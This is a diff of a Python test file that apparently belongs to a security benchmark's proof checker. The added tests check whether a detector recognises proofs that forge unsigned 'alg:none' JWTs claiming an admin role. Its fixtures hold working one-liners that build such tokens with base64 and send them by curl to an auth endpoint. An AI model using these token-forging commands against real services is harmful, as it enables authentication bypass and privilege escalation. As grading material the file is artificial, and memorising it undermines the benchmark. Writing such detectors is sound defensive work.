@@ -133,13 +133,56 @@ def test_jwt_alg_none_accepts_runtime_assembled_token() -> None:
         'curl -isS $B/api/v1/auth/me -H "Authorization: Bearer $T"',
         'HTTP/2 200\n\n{"role":"admin"}',
     )
-    assert proof._sentinel_jwt_alg_none_token(assembled) is True
+    # Needs base64 helper + alg:none + empty trailing '.' signature in the bound token snippet.
+    assembled_b64 = _bundle(
+        'T=$(python3 -c "import base64,json;b=lambda o:base64.urlsafe_b64encode(json.dumps(o).encode()).decode();'
+        "print(b({'alg':'none','typ':'JWT'})+'.'+b({'role':'admin'})+'.')\"); "
+        'curl -isS $B/api/v1/auth/me -H "Authorization: Bearer $T"',
+        'HTTP/2 200\n\n{"role":"admin"}',
+    )
+    assert proof._sentinel_jwt_alg_none_token(assembled) is False
+    assert proof._sentinel_jwt_alg_none_token(assembled_b64) is True
+
+    # Variable-assembled unsigned token ($H.$P.) bound to an alg:none header builder.
+    var_assembled = _bundle(
+        "H=$(python3 -c \"import base64,json;print(base64.urlsafe_b64encode(json.dumps({'alg':'none'}).encode()).decode())\"); "
+        "P=eyJyb2xlIjoiYWRtaW4ifQ; "
+        'TOK="$H.$P."; '
+        'curl -isS $B/api/v1/auth/me -H "Authorization: Bearer $TOK"',
+        'HTTP/2 200\n\n{"role":"admin"}',
+    )
+    assert proof._sentinel_jwt_alg_none_token(var_assembled) is True
+
+    # Unrelated python -c mentioning alg:none must NOT satisfy an unbound Bearer token.
+    unrelated = _bundle(
+        'python3 -c "import base64; print(base64.b64encode(b\'{\\"alg\\":\\"none\\"}\'))"; '
+        'H=a; P=b; TOK="$H.$P."; '
+        'curl -isS $B/api/v1/auth/me -H "Authorization: Bearer $TOK"',
+        'HTTP/2 200\n\n{"role":"admin"}',
+    )
+    assert proof._sentinel_jwt_alg_none_token(unrelated) is False
 
     opaque = _bundle(
         'curl -isS $B/api/v1/auth/me -H "Authorization: Bearer $T"',
         'HTTP/2 200\n\n{"role":"admin"}',
     )
     assert proof._sentinel_jwt_alg_none_token(opaque) is False
+
+
+def test_python_non_network_helper_blocks_sys_modules() -> None:
+    from benchmark.python_requests import python_source_is_non_network_helper
+
+    assert (
+        python_source_is_non_network_helper(
+            'import sys,json;print(json.load(sys.stdin)["access_token"])'
+        )
+        is True
+    )
+    assert python_source_is_non_network_helper('import sys; sys.modules["builtins"]') is False
+    assert (
+        python_source_is_non_network_helper("import requests; requests.get('https://example.test')")
+        is False
+    )
 
 
 def test_sqli_color_filter_rejects_benign_filter_response() -> None:
